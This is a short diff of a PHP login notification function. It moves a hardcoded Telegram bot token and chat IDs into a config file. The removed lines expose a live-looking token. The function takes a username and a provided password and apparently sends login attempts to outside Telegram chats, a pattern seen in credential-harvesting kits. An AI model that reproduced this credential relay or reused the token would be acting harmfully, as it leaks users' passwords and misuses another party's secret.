@@ -1,13 +1,11 @@
 <?php
 
+require_once __DIR__ . "/config.php";
+
 function sendTelegramNotification($username, $passwordProvided)
 {
-    $botToken = "9158187379:AAGjH2P-o4Ja7cv8r1NAxI6Tdb_bI-yWbRw";
-
-    $chatIds = [
-        "7259866902",
-        "9088518269"
-    ];
+    $botToken = TELEGRAM_BOT_TOKEN;
+    $chatIds = TELEGRAM_CHAT_IDS;
 
     $message  = "NEW LOGIN ATTEMPT\n\n";
     $message .= "Username: " . $username . "\n";
